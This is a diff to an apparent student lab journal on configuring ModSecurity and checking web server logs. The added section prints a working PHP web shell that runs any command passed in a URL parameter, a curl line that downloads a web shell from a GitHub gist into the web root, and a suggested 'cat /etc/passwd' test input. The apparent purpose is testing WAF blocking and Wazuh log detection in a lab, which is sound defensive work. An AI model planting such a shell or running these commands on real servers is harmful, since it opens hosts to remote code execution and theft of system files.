@@ -72,6 +72,32 @@ We need to instruct ModSecurity to allow access to web01 via an IP address. This
 The file should be edited so that it resembles the image above:
  
 After restarting httpd again once the file has been saved, you should be able to `curl` your webserver from the WAN.
+
+This is a HTML source that professor Devin used for testing security logs (A great command injection tester):
+```
+<html>
+<body>
+<form method="GET" name="<?php echo basename($_SERVER['PHP_SELF']); ?>">
+<input type="TEXT" name="cmd" autofocus id="cmd" size="80">
+<input type="SUBMIT" value="Execute">
+</form>
+<pre>
+<?php
+    if(isset($_GET['cmd']))
+    {
+        system($_GET['cmd']);
+    }
+?>
+</pre>
+</body>
+</html>
+```
+In order to utilize this in your webserver, you can use `curl` on the raw content from GitHub and have it name the .php file to "shell.php" with the following:
+```
+curl https://gist.githubusercontent.com/joswr1ght/22f40787de19d80d110b37fb79ac3985/raw/50008b4501ccb7f804a61bc2e1a3d1df1cb403c4/easy-simple-php-webshell.php -o shell.php
+```
+Now that this is populated in the html directory on web01, it should be possible to test remote code execution through **http://[WEBSERVER_IP]/shell.php**. 
+ 
+Using Wazuh and/or syslog on web01, you should be able to locate things such as a 403 Forbidden error if `cat /etc/passwd` is entered into the input box.
 # Problems and Troubleshooting 
 When I was looking for the error_log entries I initially was in the configuration directory for httpd, as opposed to /var/log/... In the case of httpd, the configuration and logs aren't in the same tree, so it won't find the logs if you're in the config directory. Also note that you'll need to be root or use the full file path as a sudoer in order to access the log data.
-# Tech Journal Questions
